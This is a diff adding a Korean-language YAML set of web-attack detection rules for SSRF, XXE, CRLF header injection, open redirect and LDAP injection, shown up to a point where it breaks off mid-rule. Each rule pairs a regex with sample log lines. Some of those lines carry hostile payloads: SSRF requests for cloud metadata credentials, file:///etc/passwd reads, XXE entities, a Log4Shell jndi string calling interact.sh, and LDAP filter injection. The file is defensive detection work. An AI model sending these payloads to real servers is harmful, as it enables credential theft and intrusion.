@@ -1,0 +1,316 @@
+# 웹 공격: SSRF·XXE·헤더 주입·오픈 리다이렉트·LDAP/XPath 주입
+# SelS 자체 작성 규칙 (공개된 공격 기법 설명을 바탕으로 직접 작성)
+area: web-attack
+defaults:
+  logsource: {category: webserver}
+  tags: [attack.initial_access, attack.t1190]
+rules:
+- key: wa-ssrf-aws-metadata-ip
+  title: 클라우드 메타데이터 주소(169.254.169.254) 접근 유도(SSRF)
+  description: 서버가 대신 접속하는 기능에 169.254.169.254 를 넣어 클라우드 서버의 임시 접근 키·설정을 빼내려는 서버측 요청 위조(SSRF) 시도.
+  level: critical
+  tags: &id001 [attack.credential_access, attack.t1552.005]
+  detection:
+    sel: {c-uri|re: '169\.254\.169\.254|\[?fd00:ec2::254\]?'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /img?src=http://[fd00:ec2::254]/latest/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=https://example.com/logo.png HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /net?ip=169.254.1.1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssrf-metadata-encoded-ip
+  title: 10진수·16진수로 바꾼 메타데이터 주소(SSRF 우회)
+  description: 169.254.169.254 를 2852039166, 0xa9fea9fe, 0251.0376... 같은 다른 숫자 표기로 바꿔 주소 차단을 피하는 SSRF 변형.
+  level: critical
+  tags: *id001
+  detection:
+    sel: {c-uri|re: '(?i)(https?|gopher|dict)://(2852039166|0xa9fea9fe|0xa9\.0xfe\.0xa9\.0xfe|0251\.0376\.0251\.0376|169\.254\.43518|0251\.254\.169\.254|\[::ffff:a9fe:a9fe\]|\[::ffff:169\.254\.169\.254\])'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://2852039166/latest/meta-data/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://0xa9fea9fe/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /order?no=2852039166 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://example.com/2852039166 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssrf-cloud-metadata-host
+  title: 클라우드 메타데이터 서비스 이름·경로 접근 유도(SSRF)
+  description: metadata.google.internal, /computeMetadata/v1, /metadata/instance, 100.100.100.200 등 각 클라우드의 메타데이터 서비스로 서버가 접속하게 만들려는 시도.
+  level: critical
+  tags: *id001
+  detection:
+    sel: {c-uri|re: '(?i)(metadata\.google\.internal|metadata\.goog\b|/computemetadata/v1|metadata\.azure\.com|/metadata/instance\?api-version|100\.100\.100\.200|/openstack/latest/meta_data|/latest/(meta-data|user-data|api/token)\b)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://metadata.google.internal/computeMetadata/v1/project/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /pdf?src=http://100.100.100.200/latest/meta-data/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/cloud/metadata-overview.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/meta?id=1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssrf-loopback-in-url-param
+  title: 주소 파라미터에 localhost·127.0.0.1 을 넣는 SSRF
+  description: url=http://127.0.0.1:8080/admin 처럼 서버 자신을 가리키는 주소를 넣어 외부에서 막힌 내부 관리 기능에 접근하려는 시도.
+  level: high
+  tags: [attack.t1090]
+  detection:
+    sel: {cs-uri-query|re: '(^|&)(?!(redirect_ur[il]|post_logout_redirect_uri|return_?ur[il]|returnto|return_to|next|callback_?url|success_?url)=)[\w.\[\]-]*(url|uri|link|src|source|dest|target|proxy|host|feed|image|img|domain|site|endpoint|webhook|fetch|load|path|file|resource|server|api|remote|page|data|reference)[\w.\[\]-]*=\s*(https?|ftp|ws)://(localhost|127\.\d{1,3}\.\d{1,3}\.\d{1,3}|0\.0\.0\.0|0|\[::1?\]|\[0:0:0:0:0:0:0:[01]\]|\[::ffff:127\.0\.0\.1\]|localhost\.localdomain)(:\d+)?([/?#]|$|&)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://127.0.0.1:8080/admin HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /proxy?target=http://localhost/server-status HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /img?src=http://[::]:22/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=https://example.com/a.png HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?next=/mypage HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /oauth/authorize?client_id=dev&redirect_uri=http://localhost:3000/callback HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssrf-loopback-alt-notation
+  title: 다른 숫자 표기로 바꾼 루프백 주소(SSRF 우회)
+  description: 127.0.0.1 을 2130706433, 0x7f000001, 0177.0.0.1, 127.1 처럼 다른 표기로 써서 'localhost 금지' 검사를 피하는 시도.
+  level: high
+  tags: [attack.t1090]
+  detection:
+    sel: {c-uri|re: '(?i)(https?|gopher|dict|ftp)://(2130706433|0x7f[0-9a-f]{6}|0x7f\.\w+\.\w+\.\w+|0177\.\d+\.\d+\.\d+|017700000001|127\.1(:\d+)?/|127\.0\.1(:\d+)?/)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://2130706433/admin HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://0177.0.0.1:6379/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://127.1/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://example.com/127.1/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /track?id=2130706433 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssrf-private-network-url
+  title: 주소 파라미터에 사설망 IP 를 넣는 내부망 탐색(SSRF)
+  description: url= 같은 파라미터에 10.x, 192.168.x, 172.16~31.x 같은 내부 IP 를 넣어 서버를 발판 삼아 사내망을 훑어보려는 시도.
+  level: medium
+  tags: [attack.discovery, attack.t1046]
+  falsepositives: [사내 장비 주소를 등록하는 관리 화면]
+  detection:
+    sel: {cs-uri-query|re: '(^|&)(?!(redirect_ur[il]|post_logout_redirect_uri|return_?ur[il]|returnto|return_to|next|callback_?url|success_?url)=)[\w.\[\]-]*(url|uri|link|src|source|dest|target|proxy|host|feed|image|img|domain|site|endpoint|webhook|fetch|load|path|file|resource|server|api|remote|page|data|reference)[\w.\[\]-]*=\s*(https?|ftp|gopher|dict)://(10\.\d{1,3}\.\d{1,3}\.\d{1,3}|192\.168\.\d{1,3}\.\d{1,3}|172\.(1[6-9]|2\d|3[01])\.\d{1,3}\.\d{1,3})(:\d+)?([/?#]|$|&)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://192.168.0.1:8080/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /webhook/test?endpoint=http://10.0.0.5:9200/_cat/indices HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=https://example.com/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /net?ip=192.168.0.1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssrf-gopher-scheme
+  title: gopher:// 주소를 이용한 내부 서비스 공격(SSRF)
+  description: gopher:// 는 임의의 바이트를 보낼 수 있어 SSRF 로 내부 Redis·MySQL·메일 서버에 명령을 보낼 때 쓰인다. 정상 웹 서비스에서 거의 쓰이지 않는다.
+  level: critical
+  tags: [attack.t1090]
+  detection:
+    sel: {c-uri|re: '(?i)(=|\(|^/)\s*gopher://'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=gopher://127.0.0.1:6379/_SET%2520x%2520y HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /history/gopher-protocol.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssrf-dict-ldap-tftp-scheme
+  title: dict:// ldap:// tftp:// 등 특수 주소 체계 주입(SSRF)
+  description: 'dict://, ldap://, tftp://, jar:, netdoc: 같은 비웹 주소 체계를 넣어 서버가 내부 서비스에 접속하거나 포트를 확인하게 하려는 시도.'
+  level: high
+  tags: [attack.t1090]
+  detection:
+    sel: {cs-uri-query|re: '(?i)=\s*(dict|ldap|ldaps|tftp|netdoc|jar:https?|sftp|smb|telnet)://'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=dict://127.0.0.1:11211/stats HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=tftp://198.51.100.9/x HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=https://example.com/dict/word HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=ldap+server+setup HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssrf-file-scheme
+  title: file:// 주소로 서버 로컬 파일을 읽게 하는 시도
+  description: 주소 파라미터에 file:///etc/passwd 같은 file:// 주소를 넣어 서버가 자기 디스크의 파일을 읽어 돌려주게 만드는 시도.
+  level: high
+  tags: [attack.collection, attack.t1005]
+  detection:
+    sel: {cs-uri-query|re: '(?i)=\s*file:(/|\\\\|%2f)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=file:///etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /pdf?src=file://c:/windows/win.ini HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /upload?file=report.pdf HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=file+url HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssrf-oast-callback-domain
+  title: 외부 콜백 확인용 도메인(Burp Collaborator·interactsh 등) 포함 요청
+  description: oastify.com, interact.sh, dnslog.cn 같은 '외부에서 접속이 오는지 확인하는' 서비스 주소가 들어간 요청. 블라인드 SSRF·명령 주입·Log4Shell 탐색에 흔히 쓰인다.
+  level: high
+  tags: [attack.reconnaissance, attack.t1595.002]
+  detection:
+    sel: {c-uri|re: '(?i)\.(burpcollaborator\.net|oastify\.com|interact\.sh|interactsh\.com|oast\.(pro|live|site|online|fun|me)|dnslog\.(cn|link)|ceye\.io|requestbin\.(net|com)|canarytokens\.com|bxss\.in|xss\.ht)\b'}
+    sel_ua: {c-useragent|re: '(?i)\.(burpcollaborator\.net|oastify\.com|interact\.sh|oast\.(pro|live|site|online|fun|me)|dnslog\.cn|ceye\.io)\b'}
+    condition: sel or sel_ua
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://abc123.oastify.com/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 200 512 "-" "${jndi:ldap://x.c5bq.interact.sh/a}"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=https://www.example.com/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=interact+shop HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssrf-dns-rebind-domain
+  title: 루프백으로 풀리는 와일드카드 도메인(nip.io 등)을 이용한 SSRF 우회
+  description: 127.0.0.1.nip.io, localtest.me 처럼 이름은 외부 도메인이지만 실제로는 내부 주소로 풀리는 도메인을 써서 주소 검사를 피하는 시도.
+  level: high
+  tags: [attack.t1090]
+  detection:
+    sel: {c-uri|re: '(?i)(https?|gopher|dict)://([\w-]+\.)*((127|10|169\.254|192\.168)[.-]\d{1,3}[.-]\d{1,3}([.-]\d{1,3})?\.(nip\.io|xip\.io|sslip\.io|traefik\.me)|localtest\.me|lvh\.me|vcap\.me|spoofed\.burpcollaborator\.net)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://127.0.0.1.nip.io/admin HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=http://localtest.me:8080/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /fetch?url=https://cdn.example.com/a.png HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xxe-external-entity
+  title: 외부 엔티티(<!ENTITY ... SYSTEM)를 넣는 XXE 공격
+  description: XML 의 <!ENTITY x SYSTEM "file:///etc/passwd"> 문법을 파라미터에 넣어 서버 파일을 읽거나 내부망에 접속하게 하려는 시도.
+  level: high
+  tags: [attack.collection, attack.t1005]
+  detection:
+    sel: {c-uri|re: '(?i)<!entity\s+(%\s*)?[\w.-]+\s+(system|public)\s'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?xml=%3C!DOCTYPE%20a%20[%3C!ENTITY%20x%20SYSTEM%20%22file:///etc/passwd%22%3E]%3E%3Ca%3E%26x;%3C/a%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?xml=%3Cnote%3E%3Cto%3Eadmin%3C/to%3E%3C/note%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=xml+entity+system HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xxe-inline-doctype
+  title: 내부 DTD 를 포함한 DOCTYPE 선언 주입
+  description: <!DOCTYPE x [ ... ]> 처럼 문서 안에 DTD 를 직접 넣는 형태는 XXE·엔티티 폭탄(Billion Laughs) 공격의 출발점이다.
+  level: medium
+  tags: [attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)<!doctype\s+[\w:.-]+\s*(\[|(system|public)\s)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?xml=%3C!DOCTYPE%20foo%20[%3C!ENTITY%20a%20%22aaaa%22%3E]%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?xml=%3C!DOCTYPE%20html%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=doctype+html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xxe-xinclude
+  title: XInclude 로 서버 파일을 끌어오는 XML 주입
+  description: DOCTYPE 을 막는 곳에서도 xi:include href="file:///..." 로 서버 파일을 XML 문서에 끼워 넣으려는 시도.
+  level: high
+  tags: [attack.collection, attack.t1005]
+  detection:
+    sel: {c-uri|re: '(?i)<\s*xi:include\b|xmlns:xi\s*=\s*[''\"]?http://www\.w3\.org/2001/xinclude'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?x=%3Cfoo%20xmlns:xi=%22http://www.w3.org/2001/XInclude%22%3E%3Cxi:include%20parse=%22text%22%20href=%22file:///etc/passwd%22/%3E%3C/foo%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=xinclude+tutorial HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-crlf-header-injection
+  title: '%0d%0a 줄바꿈으로 응답 헤더를 끼워 넣는 CRLF 주입'
+  description: '파라미터에 %0d%0aSet-Cookie: 같은 줄바꿈+헤더를 넣어 서버 응답에 가짜 헤더(쿠키 심기·이동)를 끼워 넣으려는 시도.'
+  level: high
+  tags: [attack.t1190]
+  detection:
+    sel: {c-uri-raw|re: '(?i)(%0d%0a|%0a|%0d|%250d%250a|%e5%98%8a%e5%98%8d)(%20|%09|\+)*(set-cookie|location|content-(type|length|security-policy)|x-[\w-]+|refresh|access-control-allow-[\w-]+|host)(%3a|:)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /redirect?url=/home%0d%0aSet-Cookie:%20sid=attacker HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /lang?l=ko%0aLocation:%20http://198.51.100.9/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /form?memo=line1%0d%0aline2 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a?x=Set-Cookie HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-crlf-response-splitting
+  title: 빈 줄(%0d%0a%0d%0a)로 응답 본문까지 꾸미는 HTTP 응답 분할
+  description: 줄바꿈을 두 번 넣어 헤더를 끝내고 공격자가 만든 본문(HTML·스크립트)을 응답에 덧붙이려는 응답 분할 공격.
+  level: high
+  tags: [attack.t1190]
+  detection:
+    sel: {c-uri-raw|re: '(?i)(%0d%0a%0d%0a|%0a%0a|%250d%250a%250d%250a)(%20)*(%3c|<|http/1)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /r?u=x%0d%0a%0d%0a%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /r?u=x%0d%0a%0d%0aHTTP/1.1%20200%20OK HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /form?memo=a%0d%0a%0d%0ab HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-crlf-email-header-injection
+  title: '메일 헤더 주입(%0aBcc: 등)으로 스팸 발송 시도'
+  description: '문의 폼의 이메일·제목 칸에 줄바꿈과 Bcc:, Cc:, To: 를 넣어 서버 메일 기능으로 대량 스팸을 보내려는 시도.'
+  level: medium
+  tags: [attack.t1190]
+  detection:
+    sel: {c-uri-raw|re: '(?i)(%0d%0a|%0a|%0d)(%20)*(bcc|cc|to|from|subject|reply-to)(%3a|:)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /contact?email=a%40example.com%0aBcc:%20victim%40example.com HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /contact?subject=hello%0aworld HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /contact?email=a%40example.com HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-open-redirect-scheme-relative
+  title: //, /\ 등 우회 표기를 이용한 오픈 리다이렉트
+  description: next=//공격자사이트 나 /\공격자사이트 처럼 사이트 내부 주소로 보이게 꾸며 로그인 후 피싱 사이트로 보내려는 시도.
+  level: medium
+  tags: [attack.t1566.002]
+  detection:
+    sel: {cs-uri-query|re: '(?i)(^|&)(redirect|redirect_?ur[il]|return|return_?url|returnto|return_to|next|continue|goto|dest|destination|redir|forward|target|r|u|url|back|callback|success_?url|login_?url)=\s*(//|/\\|\\\\|/%09/|/\t/|\\/|https?:/\\|https?:\\\\|https?:/[^/])[^/&]'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?next=//198.51.100.9/phish HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /logout?redirect=/\198.51.100.9 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /go?url=https:/198.51.100.9 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?next=/mypage/orders HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /go?url=https://example.com/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-open-redirect-userinfo-trick
+  title: '@ 기호로 도메인을 속이는 리다이렉트 주소'
+  description: https://example.com@공격자 처럼 @ 앞부분을 신뢰 도메인으로 꾸며 실제로는 다른 사이트로 이동시키는 기법.
+  level: medium
+  tags: [attack.t1566.002]
+  detection:
+    sel: {cs-uri-query|re: '(?i)(^|&)[\w-]*(redirect|return|next|continue|goto|dest|redir|forward|target|url|callback|back)[\w-]*=\s*(https?:)?//[^/?#&@]*@[^&]'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?next=https://example.com@198.51.100.9/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?next=https://example.com/mail?to=a@example.com HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ldap-injection
+  title: LDAP 필터 주입(*)(uid=*) 등)
+  description: 로그인·검색 파라미터에 *)(uid=*))(|(uid=* 같은 LDAP 필터 문법을 넣어 인증을 우회하거나 디렉터리 정보를 빼내려는 시도.
+  level: high
+  tags: [attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)\*?\)\s*\(\s*[|&!]?\s*\(?\s*(uid|cn|objectclass|mail|samaccountname|userpassword|sn|givenname|memberof)\s*=|\)\s*\(\s*\|\s*\('}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?user=*)(uid=*))(|(uid=*&pw=x HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /dir?name=admin)(%7C(objectClass=*) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
